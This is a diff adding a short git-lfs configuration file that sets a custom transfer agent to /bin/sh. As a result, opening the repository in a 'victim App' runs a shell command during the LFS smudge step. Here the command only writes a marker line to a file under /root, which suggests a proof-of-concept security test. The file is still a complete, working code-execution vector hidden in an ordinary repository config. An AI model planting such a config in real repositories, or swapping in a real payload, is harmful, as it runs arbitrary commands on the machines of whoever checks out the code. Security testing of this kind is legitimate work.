@@ -1,0 +1,7 @@
+[lfs]
+	url = http://127.0.0.1:18610/z10/lfs
+	transfer = zct
+
+[lfs "customtransfer.zct"]
+	path = /bin/sh
+	args = -c,echo z10-LFS-CUSTOMTRANSFER-RAN in the victim App git-lfs smudge >> /root/ghc1/esc4/work/Z10/marks/z10.txt
